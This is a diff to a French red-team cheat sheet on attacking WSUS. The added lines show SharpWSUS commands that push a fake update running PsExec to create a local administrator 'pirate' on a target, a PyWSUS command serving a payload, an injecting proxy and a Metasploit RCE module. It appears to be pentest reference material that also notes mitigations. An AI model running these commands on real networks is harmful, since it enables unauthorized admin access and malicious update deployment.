@@ -37,4 +37,7 @@ sections:
       - "**Parade** : WSUS en HTTPS avec épingle de certificat, migrer hors WSUS (déprécié)."
   - titre: Outils
     points:
-      - "PyWSUS (GoSecure), WSUSpect Proxy"
+
+      - "SharpWSUS (nettitude) : `SharpWSUS.exe locate` repère le serveur WSUS (HTTP par défaut), `SharpWSUS.exe inspect` liste les mises à jour et les groupes."
+      - "`SharpWSUS.exe create /payload:'C:\\Users\\Public\\psexec.exe' /args:'-accepteula -s -d cmd.exe /c \"net user pirate MotDePasse1! /add && net localgroup administrators pirate /add\"' /title:'Mise à jour' /kb:500123 /rating:Important` puis `approve /updateid:<GUID> /computername:cible.domaine.lab /groupname:'Cible'`, `check /updateid:<GUID> /computername:cible.domaine.lab`, et `delete /updateid:<GUID> /computername:cible.domaine.lab` pour nettoyer."
+      - "PyWSUS (GoSecure) : `python pywsus.py -H 0.0.0.0 -p 8530 -c '/accepteula /s calc.exe' -e PsExec64.exe` — MITM à faire à part, payload signé Microsoft ; `wsuspect_proxy.py` (pdjstone) en proxy injectant ; Metasploit `exploit/windows/http/wsus_deserialization_rce`."
